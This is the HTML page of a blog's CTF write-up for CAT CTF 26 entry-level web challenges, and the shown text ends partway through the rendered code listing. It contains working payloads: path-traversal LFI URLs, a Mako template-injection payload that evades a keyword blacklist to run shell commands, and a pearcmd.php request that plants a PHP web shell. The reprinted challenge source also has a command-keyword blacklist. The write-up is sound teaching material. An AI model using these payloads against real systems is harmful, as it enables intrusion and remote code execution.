@@ -1,0 +1,635 @@
+<!DOCTYPE html>
+<html lang="en" dir="auto" data-theme="auto">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<meta name="robots" content="index, follow">
+<title>CAT CTF 26: Entry Level Web Writeups | MrDurdenEG</title>
+<meta name="keywords" content="CTF, Web Exploitation, LFI, SSTI, RCE, PHP, Mako">
+<meta name="description" content="Writeups for the entry-level web challenges from CAT CTF 26, featuring LFI to SSTI chains, HTTP method manipulation, and exploiting pearcmd.php for RCE.">
+<meta name="author" content="Tyler">
+<link rel="canonical" href="http://localhost:1313/posts/post1/">
+<link crossorigin="anonymous" href="/assets/css/stylesheet.84fa7cad4ac788a7a4b78f2470af93d5f01e0c73d96dfd059c570dc91f7f8d1d.css" integrity="sha256-hPp8rUrHiKekt48kcK&#43;T1fAeDHPZbf0FnFcNyR9/jR0=" rel="preload stylesheet" as="style">
+<link rel="icon" href="http://localhost:1313/favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="http://localhost:1313/favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="http://localhost:1313/favicon-32x32.png">
+<link rel="apple-touch-icon" href="http://localhost:1313/apple-touch-icon.png">
+<link rel="mask-icon" href="http://localhost:1313/safari-pinned-tab.svg">
+<meta name="theme-color" content="#2e2e33">
+<meta name="msapplication-TileColor" content="#2e2e33">
+<link rel="alternate" hreflang="en" href="http://localhost:1313/posts/post1/">
+<noscript>
+    <style>
+        #theme-toggle,
+        .top-link {
+            display: none;
+        }
+
+    </style>
+    <style>
+        @media (prefers-color-scheme: dark) {
+            :root {
+                --theme: rgb(29, 30, 32);
+                --entry: rgb(46, 46, 51);
+                --primary: rgb(218, 218, 219);
+                --secondary: rgb(155, 156, 157);
+                --tertiary: rgb(65, 66, 68);
+                --content: rgb(196, 196, 197);
+                --code-block-bg: rgb(46, 46, 51);
+                --code-bg: rgb(55, 56, 62);
+                --border: rgb(51, 51, 51);
+                color-scheme: dark;
+            }
+
+            .list {
+                background: var(--theme);
+            }
+
+            .toc {
+                background: var(--entry);
+            }
+        }
+
+    </style>
+</noscript>
+<script>
+    if (localStorage.getItem("pref-theme") === "dark") {
+        document.querySelector("html").dataset.theme = 'dark';
+    } else if (localStorage.getItem("pref-theme") === "light") {
+       document.querySelector("html").dataset.theme = 'light';
+    } else if (window.matchMedia('(prefers-color-scheme: dark)').matches) {
+        document.querySelector("html").dataset.theme = 'dark';
+    } else {
+        document.querySelector("html").dataset.theme = 'light';
+    }
+
+</script><meta property="og:url" content="http://localhost:1313/posts/post1/">
+  <meta property="og:site_name" content="MrDurdenEG">
+  <meta property="og:title" content="CAT CTF 26: Entry Level Web Writeups">
+  <meta property="og:description" content="Writeups for the entry-level web challenges from CAT CTF 26, featuring LFI to SSTI chains, HTTP method manipulation, and exploiting pearcmd.php for RCE.">
+  <meta property="og:locale" content="en">
+  <meta property="og:type" content="article">
+    <meta property="article:section" content="posts">
+    <meta property="article:published_time" content="2026-03-24T12:00:00+02:00">
+    <meta property="article:modified_time" content="2026-03-24T12:00:00+02:00">
+    <meta property="article:tag" content="CTF">
+    <meta property="article:tag" content="Web Exploitation">
+    <meta property="article:tag" content="LFI">
+    <meta property="article:tag" content="SSTI">
+    <meta property="article:tag" content="RCE">
+    <meta property="article:tag" content="PHP">
+
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="CAT CTF 26: Entry Level Web Writeups">
+  <meta name="twitter:description" content="Writeups for the entry-level web challenges from CAT CTF 26, featuring LFI to SSTI chains, HTTP method manipulation, and exploiting pearcmd.php for RCE.">
+
+
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    {
+      "@type": "ListItem",
+      "position":  1 ,
+      "name": "Posts",
+      "item": "http://localhost:1313/posts/"
+    }, 
+    {
+      "@type": "ListItem",
+      "position":  2 ,
+      "name": "CAT CTF 26: Entry Level Web Writeups",
+      "item": "http://localhost:1313/posts/post1/"
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "CAT CTF 26: Entry Level Web Writeups",
+  "name": "CAT CTF 26: Entry Level Web Writeups",
+  "description": "Writeups for the entry-level web challenges from CAT CTF 26, featuring LFI to SSTI chains, HTTP method manipulation, and exploiting pearcmd.php for RCE.",
+  "keywords": [
+    "CTF", "Web Exploitation", "LFI", "SSTI", "RCE", "PHP", "Mako"
+  ],
+  "articleBody": "Hey guys this a writeup for the web challenges that i solved\nAdmin Jokes — LFI chained with SSTI when i opened the challenge it show a normal admin portal with some jokes lets discover those jokes :) okay lets close it again 🤐…. i mean lets discover the ‘joke’ parameter i make it joke=0 hmmmm lets try something (the challenge updated this and remove the error message it was unintended) http://167.99.34.2:5008/jokes?joke=../../../../../../etc/passwd\nnow we got there, lets figure out the flag http://167.99.34.2:5008/jokes?joke=../../../../../../flag.txt\nCATF{Fake_Flag_Try_Harder_Buddy} i got the flag 🤩 but don’t rush its a fake flag :( lets go through /app http://167.99.34.2:5008/jokes?joke=../../../../../../app/\nJoke\nfrom flask import Flask, abort, request, send_from_directory from mako.template import Template import os app = Flask(__name__) BLACKLIST = [\"os\", \"system\", \"eval\", \"popen\", \"subprocess\"] JOKES_DIR = os.path.join(app.root_path, \"public/content/data/jokes\") @app.errorhandler(404) def not_found(_error): return \"Not Found\", 404 @app.route(\"/\") def index(): return \"\"\" Welcome Admin Jokes Portal Your daily dose of sysadmin humor! View Joke #1 \"\"\" @app.route(\"/jokes\") def jokes(): joke_id = request.args.get(\"joke\", \"1\") try: # LFI vulnerability - no path sanitization # Support both \"1\" and \"joke1.txt\" formats for normal jokes if joke_id.isdigit(): joke_id = f\"joke{joke_id}.txt\" # Vulnerable: direct path concatenation from jokes directory # This allows ../../../ traversal attacks file_path = f\"{JOKES_DIR}/{joke_id}\" if os.path.isdir(file_path): files = os.listdir(file_path) files.sort() html = \"\" html += \"Directory Listing\" listing_root = joke_id.rstrip(\"/\") for f in files: next_path = f\"{listing_root}/{f}\" if listing_root else f if os.path.isdir(os.path.join(file_path, f)): html += f'{f}/\\n' else: html += f'{f}\\n' html += \"\" return html with open(file_path, 'r') as f: content = f.read() return f\"\"\" Joke {content} Back to Home \"\"\" except FileNotFoundError: abort(404) except PermissionError: abort(403) except OSError: abort(404) except Exception: abort(500) @app.route(\"/admin/profile\") def admin_profile(): name = request.args.get(\"name\", \"Admin\") lowered = name.lower() if any(token in lowered for token in BLACKLIST): return \"Blocked by security filter.\", 403 template = Template(f\"Admin ProfileWelcome, {name}\") return template.render() @app.route(\"/system/\") @app.route(\"/system\") def system_index(): try: system_dir = \"/system\" files = os.listdir(system_dir) files.sort() html = \"\" html += \"Index of /system/\" for f in files: if os.path.isdir(os.path.join(system_dir, f)): html += f'{f}/\\n' else: html += f'{f}\\n' html += \"\" return html except Exception as e: return f\"Error: {str(e)}\", 500 @app.route(\"/system/\") def system_file(filename): return send_from_directory(\"/system\", filename, mimetype=\"text/plain\") if __name__ == \"__main__\": app.run(host=\"0.0.0.0\", port=5000) we can see the endpoint clearly @app.route(“/admin/profile”)\nand we see the system directory http://167.99.34.2:5008/jokes?joke=../../../../../../system/app.py\nwe got it without rendering Joke\n\"\"\" Admin Profile Preview Module This module handles admin profile previews with Mako templates. Security: Input validation applied before template rendering. Note: Some dangerous functions are filtered for security. \"\"\" from flask import request, Response from mako.template import Template def render_profile(name): \"\"\" Renders admin profile using Mako template engine. Security measures: - Input sanitization applied - Blacklist filter for dangerous keywords - Direct template rendering (fast performance) Known filtered terms include things like: - System-level operations - Code evaluation functions - Module import mechanisms - Process execution calls \"\"\" # Security filter applied here lowered = name.lower() # Filter implementation (exact terms not shown for security) # ... blacklist checking logic ... template = Template(f\"Admin ProfileWelcome, {name}\") return template.render() # Exposed endpoint: # GET /admin/profile?name= hmmmmmmmmmmm wb 7*7 in the code we see BLACKLIST = [“os”, “system”, “eval”, “popen”, “subprocess”] we should escape it we can construct strings to avoid matching the blacklist __import__(‘o’ + ‘s’) ${__import__('o'+'s').__dict__['pop'+'en']('ls -la /').read()} ${__import__('o'+'s').__dict__['pop'+'en']('/readflagbinary').read()} finally CATF{Mak0_LF1_2_SSTI_Adm1n_J0k3s_Pwn3d_9f4e2b7c}\nHeadache — it’s all about the challenge name we have two endpoints Get Flag and Admin Portal\nget flag http://167.99.34.2:5000/api/flag\nback to admin portal whatever i try it gives Invalid session context. back again to get flag i used burp suite to see the request lets see options\nhead ????? like headache?????? okayyy CATF{M4Yb3_Us1ng_y0ur_H34D_1S_us3full}\nI love PHP — not really PHP is a weird way to spell RCE\na good hint it clearly show that there a parameter named file and take file:// LFI http://167.99.34.2:8888/?file=file:///etc/passwd\nlets show flag now http://167.99.34.2:8888/?file=file:///flag.php i tried to show the web file it self http://167.99.34.2:8888/?file=file:///var/www/html/index.php i keep trying some files but it keeps gimme warning did u know we can get RCE from LFI using pearcmd.php file ? /usr/local/lib/php/pearcmd.php\n?file=/path/to/pearcmd.php\u0026+config-create+/\u003c?=system($_GET[1]);?\u003e+/tmp/anyname.php i try this http://167.99.34.2:8888/?+config-create+/\u0026file=file:///usr/local/lib/php/pearcmd.php\u0026/+/tmp/tyler.php it successfully created the file buuuuut /%3C?=system($_GET[1]);?%3E/ its url decoded so we can’t run the commands lets try send it through burp suite\nGET /?+config-create+/\u0026file=file:///usr/local/lib/php/pearcmd.php\u0026/\u003c?=system($_GET[1]);?\u003e+/tmp/ox7yl3r.php HTTP/1.1 Host: 167.99.34.2:8888 Upgrade-Insecure-Requests: 1 User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8 Sec-GPC: 1 Accept-Language: en-US,en;q=0.9 Accept-Encoding: gzip, deflate, br Connection: keep-alive see it went right \u003c?=system($_GET[1]);?\u003e lets open the file we created http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php it asked for the second parameter 1 in the \u003c?=system($_GET[1]);?\u003e http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php\u00261=id okay we got there lets see what in the root dir http://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php\u00261=ls+-la+/ /readflag\nhttp://167.99.34.2:8888/?file=file:///tmp/ox7yl3r.php\u00261=/readflag CATF{TH3_M05T_TH1NG_1_L0V3_AB0UT_PHP_15_TH4T_H0W3V3R_SM4LL_TH3_C0D3_15_Y0U_C4N_ALW4Y5_G3T_4N_RCE}\n",
+  "wordCount" : "767",
+  "inLanguage": "en",
+  "datePublished": "2026-03-24T12:00:00+02:00",
+  "dateModified": "2026-03-24T12:00:00+02:00",
+  "author":{
+    "@type": "Person",
+    "name": "Tyler"
+  },
+  "mainEntityOfPage": {
+    "@type": "WebPage",
+    "@id": "http://localhost:1313/posts/post1/"
+  },
+  "publisher": {
+    "@type": "Organization",
+    "name": "MrDurdenEG",
+    "logo": {
+      "@type": "ImageObject",
+      "url": "http://localhost:1313/favicon.ico"
+    }
+  }
+}
+</script>
+</head>
+<body id="top">
+    <header class="header">
+    <nav class="header-nav">
+        <div class="logo">
+            <a href="http://localhost:1313/" accesskey="h" title="MrDurdenEG (Alt + H)">MrDurdenEG</a>
+            <div class="logo-switches">
+                <button id="theme-toggle" class="theme-toggle" accesskey="t" title="(Alt + T)" aria-label="Toggle theme">
+                    <svg class="moon" xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24"
+                        fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"
+                        stroke-linejoin="round">
+                        <path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path>
+                    </svg>
+                    <svg class="sun" xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24"
+                        fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"
+                        stroke-linejoin="round">
+                        <circle cx="12" cy="12" r="5"></circle>
+                        <line x1="12" y1="1" x2="12" y2="3"></line>
+                        <line x1="12" y1="21" x2="12" y2="23"></line>
+                        <line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line>
+                        <line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line>
+                        <line x1="1" y1="12" x2="3" y2="12"></line>
+                        <line x1="21" y1="12" x2="23" y2="12"></line>
+                        <line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line>
+                        <line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line>
+                    </svg>
+                </button>
+            </div>
+        </div>
+        <ul id="menu" class="menu">
+            <li>
+                <a href="http://localhost:1313/posts/" title="Writeups">
+                    <span>Writeups</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/categories/" title="Categories">
+                    <span>Categories</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/tags/" title="Tags">
+                    <span>Tags</span>
+                </a>
+            </li>
+        </ul>
+    </nav>
+</header>
+<main class="main">
+
+<article class="post-single">
+  <header class="post-header">
+    
+    <h1 class="post-title entry-hint-parent">
+      CAT CTF 26: Entry Level Web Writeups
+    </h1>
+    <div class="post-meta">
+
+<span title='2026-03-24 12:00:00 +0200 EET'>March 24, 2026</span>&nbsp;·&nbsp;<span>4 min</span>&nbsp;·&nbsp;<span>Tyler</span>
+
+</div>
+  </header> <details class="toc" >
+    <summary accesskey="c" title="(Alt + C)">
+        <span class="title">Table of Contents</span>
+    </summary>
+
+    <div class="inner"><ul>
+            <li>
+                <a href="#admin-jokes--lfi-chained-with-ssti" aria-label="Admin Jokes — LFI chained with SSTI">Admin Jokes — LFI chained with SSTI</a></li>
+            <li>
+                <a href="#headache--its-all-about-the-challenge-name" aria-label="Headache — it’s all about the challenge name">Headache — it’s all about the challenge name</a></li>
+            <li>
+                <a href="#i-love-php--not-really" aria-label="I love PHP — not really">I love PHP — not really</a>
+            </li>
+        </ul>
+    </div>
+</details>
+
+  <div class="post-content md-content"><p>Hey guys this a writeup for the web challenges that i solved</p>
+<h2 id="admin-jokes--lfi-chained-with-ssti">Admin Jokes — LFI chained with SSTI<a hidden class="anchor" aria-hidden="true" href="#admin-jokes--lfi-chained-with-ssti">#</a></h2>
+<p>when i opened the challenge it show a normal admin portal with some jokes
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/1.png"></p>
+<p>lets discover those jokes :)
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/2.png"></p>
+<p>okay lets close it again 🤐…. i mean lets discover the ‘joke’ parameter
+i make it joke=0
+<img alt="Press enter or click to view image in full size" loading="lazy" src="/images/3.png"></p>
+<p>hmmmm lets try something
+(the challenge updated this and remove the error message it was unintended)
+http://167.99.34.2:5008/jokes?joke=../../../../../../etc/passwd</p>
+<p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/4.png"></p>
+<p>now we got there, lets figure out the flag
+http://167.99.34.2:5008/jokes?joke=../../../../../../flag.txt</p>
+<p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/5.png"></p>
+<p>CATF{Fake_Flag_Try_Harder_Buddy}
+i got the flag 🤩 but don’t rush its a fake flag :(
+lets go through /app
+http://167.99.34.2:5008/jokes?joke=../../../../../../app/</p>
+<p><img alt="Press enter or click to view image in full size" loading="lazy" src="/images/6.png"></p>
+<p>Joke</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> flask <span style="color:#f92672">import</span> Flask, abort, request, send_from_directory
+</span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> mako.template <span style="color:#f92672">import</span> Template
+</span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>app <span style="color:#f92672">=</span> Flask(__name__)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>BLACKLIST <span style="color:#f92672">=</span> [<span style="color:#e6db74">&#34;os&#34;</span>, <span style="color:#e6db74">&#34;system&#34;</span>, <span style="color:#e6db74">&#34;eval&#34;</span>, <span style="color:#e6db74">&#34;popen&#34;</span>, <span style="color:#e6db74">&#34;subprocess&#34;</span>]
+</span></span><span style="display:flex;"><span>JOKES_DIR <span style="color:#f92672">=</span> os<span style="color:#f92672">.</span>path<span style="color:#f92672">.</span>join(app<span style="color:#f92672">.</span>root_path, <span style="color:#e6db74">&#34;public/content/data/jokes&#34;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.errorhandler</span>(<span style="color:#ae81ff">404</span>)
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">not_found</span>(_error):
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> <span style="color:#e6db74">&#34;Not Found&#34;</span>, <span style="color:#ae81ff">404</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#34;/&#34;</span>)
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">index</span>():
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> <span style="color:#e6db74">&#34;&#34;&#34;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Welcome
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Admin Jokes Portal
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Your daily dose of sysadmin humor!
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">View Joke #1
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    &#34;&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#34;/jokes&#34;</span>)
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">jokes</span>():
+</span></span><span style="display:flex;"><span>    joke_id <span style="color:#f92672">=</span> request<span style="color:#f92672">.</span>args<span style="color:#f92672">.</span>get(<span style="color:#e6db74">&#34;joke&#34;</span>, <span style="color:#e6db74">&#34;1&#34;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">try</span>:
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e"># LFI vulnerability - no path sanitization</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e"># Support both &#34;1&#34; and &#34;joke1.txt&#34; formats for normal jokes</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> joke_id<span style="color:#f92672">.</span>isdigit():
+</span></span><span style="display:flex;"><span>            joke_id <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;joke</span><span style="color:#e6db74">{</span>joke_id<span style="color:#e6db74">}</span><span style="color:#e6db74">.txt&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e"># Vulnerable: direct path concatenation from jokes directory</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e"># This allows ../../../ traversal attacks</span>
+</span></span><span style="display:flex;"><span>        file_path <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;</span><span style="color:#e6db74">{</span>JOKES_DIR<span style="color:#e6db74">}</span><span style="color:#e6db74">/</span><span style="color:#e6db74">{</span>joke_id<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> os<span style="color:#f92672">.</span>path<span style="color:#f92672">.</span>isdir(file_path):
+</span></span><span style="display:flex;"><span>          files <span style="color:#f92672">=</span> os<span style="color:#f92672">.</span>listdir(file_path)
+</span></span><span style="display:flex;"><span>          files<span style="color:#f92672">.</span>sort()
+</span></span><span style="display:flex;"><span>          html <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>          html <span style="color:#f92672">+=</span> <span style="color:#e6db74">&#34;Directory Listing&#34;</span>
+</span></span><span style="display:flex;"><span>          listing_root <span style="color:#f92672">=</span> joke_id<span style="color:#f92672">.</span>rstrip(<span style="color:#e6db74">&#34;/&#34;</span>)
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">for</span> f <span style="color:#f92672">in</span> files:
+</span></span><span style="display:flex;"><span>            next_path <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;</span><span style="color:#e6db74">{</span>listing_root<span style="color:#e6db74">}</span><span style="color:#e6db74">/</span><span style="color:#e6db74">{</span>f<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span> <span style="color:#66d9ef">if</span> listing_root <span style="color:#66d9ef">else</span> f
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">if</span> os<span style="color:#f92672">.</span>path<span style="color:#f92672">.</span>isdir(os<span style="color:#f92672">.</span>path<span style="color:#f92672">.</span>join(file_path, f)):
+</span></span><span style="display:flex;"><span>              html <span style="color:#f92672">+=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;</span><span style="color:#e6db74">{</span>f<span style="color:#e6db74">}</span><span style="color:#e6db74">/</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#39;</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">else</span>:
+</span></span><span style="display:flex;"><span>              html <span style="color:#f92672">+=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;</span><span style="color:#e6db74">{</span>f<span style="color:#e6db74">}</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#39;</span>
+</span></span><span style="display:flex;"><span>          html <span style="color:#f92672">+=</span> <span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">return</span> html
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">with</span> open(file_path, <span style="color:#e6db74">&#39;r&#39;</span>) <span style="color:#66d9ef">as</span> f:
+</span></span><span style="display:flex;"><span>          content <span style="color:#f92672">=</span> f<span style="color:#f92672">.</span>read()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;&#34;&#34;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Joke
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">{</span>content<span style="color:#e6db74">}</span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">Back to Home
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    &#34;&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">except</span> <span style="color:#a6e22e">FileNotFoundError</span>:
+</span></span><span style="display:flex;"><span>        abort(<span style="color:#ae81ff">404</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">except</span> <span style="color:#a6e22e">PermissionError</span>:
+</span></span><span style="display:flex;"><span>        abort(<span style="color:#ae81ff">403</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">except</span> <span style="color:#a6e22e">OSError</span>:
+</span></span><span style="display:flex;"><span>        abort(<span style="color:#ae81ff">404</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">except</span> <span style="color:#a6e22e">Exception</span>:
+</span></span><span style="display:flex;"><span>        abort(<span style="color:#ae81ff">500</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#34;/admin/profile&#34;</span>)
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">admin_profile</span>():
+</span></span><span style="display:flex;"><span>    name <span style="color:#f92672">=</span> request<span style="color:#f92672">.</span>args<span style="color:#f92672">.</span>get(<span style="color:#e6db74">&#34;name&#34;</span>, <span style="color:#e6db74">&#34;Admin&#34;</span>)
+</span></span><span style="display:flex;"><span>    lowered <span style="color:#f92672">=</span> name<span style="color:#f92672">.</span>lower()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> any(token <span style="color:#f92672">in</span> lowered <span style="color:#66d9ef">for</span> token <span style="color:#f92672">in</span> BLACKLIST):
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#e6db74">&#34;Blocked by security filter.&#34;</span>, <span style="color:#ae81ff">403</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    template <span style="color:#f92672">=</span> Template(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;Admin ProfileWelcome, </span><span style="color:#e6db74">{</span>name<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> template<span style="color:#f92672">.</span>render()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#34;/system/&#34;</span>)
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#34;/system&#34;</span>)
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">system_index</span>():
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">try</span>:
+</span></span><span style="display:flex;"><span>        system_dir <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;/system&#34;</span>
+</span></span><span style="display:flex;"><span>        files <span style="color:#f92672">=</span> os<span style="color:#f92672">.</span>listdir(system_dir)
+</span></span><span style="display:flex;"><span>        files<span style="color:#f92672">.</span>sort()
+</span></span><span style="display:flex;"><span>        html <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>        html <span style="color:#f92672">+=</span> <span style="color:#e6db74">&#34;Index of /system/&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">for</span> f <span style="color:#f92672">in</span> files:
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">if</span> os<span style="color:#f92672">.</span>path<span style="color:#f92672">.</span>isdir(os<span style="color:#f92672">.</span>path<span style="color:#f92672">.</span>join(system_dir, f)):
+</span></span><span style="display:flex;"><span>                html <span style="color:#f92672">+=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;</span><span style="color:#e6db74">{</span>f<span style="color:#e6db74">}</span><span style="color:#e6db74">/</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#39;</span>
+</span></span><span style="display:flex;"><span>            <span style="color:#66d9ef">else</span>:
+</span></span><span style="display:flex;"><span>                html <span style="color:#f92672">+=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;</span><span style="color:#e6db74">{</span>f<span style="color:#e6db74">}</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#39;</span>
+</span></span><span style="display:flex;"><span>        html <span style="color:#f92672">+=</span> <span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> html
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">except</span> <span style="color:#a6e22e">Exception</span> <span style="color:#66d9ef">as</span> e:
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;Error: </span><span style="color:#e6db74">{</span>str(e)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>, <span style="color:#ae81ff">500</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#34;/system/&#34;</span>)
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">system_file</span>(filename):
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> send_from_directory(<span style="color:#e6db74">&#34;/system&#34;</span>, filename, mimetype<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/plain&#34;</span>)
+</span></span><span style="display:flex;"><span>
